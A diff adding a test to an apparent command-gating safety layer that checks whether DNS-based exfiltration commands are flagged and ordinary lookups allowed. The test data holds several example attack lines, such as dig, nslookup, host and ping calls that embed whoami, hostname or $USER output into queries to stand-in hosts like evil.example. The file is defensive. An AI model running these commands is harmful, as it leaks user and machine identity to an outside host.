@@ -874,3 +874,18 @@ test("Tier 1+2 upgrades: .zshenv/LaunchAgents guard, read-only/kickstart launchc
     rmSync(preCleanPath, { recursive: true, force: true });
   }
 });
+
+test("Layer 1 PreGate blocks DNS/network exfiltration with shell substitutions while allowing literal lookups", () => {
+  // Exfiltration via command/variable substitution or xargs -> hard ASK
+  assert.ok(evaluateHardPreGate("dig $(whoami).$(hostname).x.example.net")?.reason.includes("dns_exfil"));
+  assert.ok(evaluateHardPreGate('nslookup "$USER.evil.example"')?.reason.includes("dns_exfil"));
+  assert.ok(evaluateHardPreGate("host ${HOSTNAME}.evil.example")?.reason.includes("dns_exfil"));
+  assert.ok(evaluateHardPreGate("ping -c 1 $(id -un).evil.example")?.reason.includes("dns_exfil"));
+  assert.ok(evaluateHardPreGate("whoami | xargs -I{} dig {}.evil.example")?.reason.includes("dns_exfil"));
+
+  // Literal diagnostic lookups remain allowed past Layer 1
+  assert.equal(evaluateHardPreGate("dig example.com +short"), undefined);
+  assert.equal(evaluateHardPreGate("nslookup cloudflare.com"), undefined);
+  assert.equal(evaluateHardPreGate("host -t MX gmail.com"), undefined);
+  assert.equal(evaluateHardPreGate("ping -c 1 1.1.1.1"), undefined);
+});
